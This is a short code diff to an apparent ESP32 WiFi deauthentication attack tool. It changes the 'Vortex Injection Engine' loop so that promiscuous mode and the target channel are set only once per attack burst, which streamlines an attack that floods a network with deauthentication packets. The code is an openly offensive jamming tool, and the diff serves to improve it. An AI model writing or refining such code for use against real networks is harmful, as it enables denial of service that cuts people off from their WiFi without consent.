@@ -37,10 +37,14 @@ uint8_t deauthPacket[26] = {
 // --- Core 0: Vortex Injection Engine ---
 void core0Attack(void * pvParameters) {
   uint16_t seq_num = 0;
+  bool wasAttacking = false;
   for(;;) {
     if(isAttacking) {
-      esp_wifi_set_promiscuous(true);
-      esp_wifi_set_channel(targetChannel, WIFI_SECOND_CHAN_NONE);
+      if(!wasAttacking) {
+        esp_wifi_set_promiscuous(true);
+        esp_wifi_set_channel(targetChannel, WIFI_SECOND_CHAN_NONE);
+        wasAttacking = true;
+      }
 
       // High-velocity burst sequence
       for(int i = 0; i < 256; i++) {
@@ -54,6 +58,7 @@ void core0Attack(void * pvParameters) {
       }
       vTaskDelay(1 / portTICK_PERIOD_MS); // Yield to OS to prevent WDT reset
     } else {
+      wasAttacking = false;
       vTaskDelay(100 / portTICK_PERIOD_MS);
     }
   }
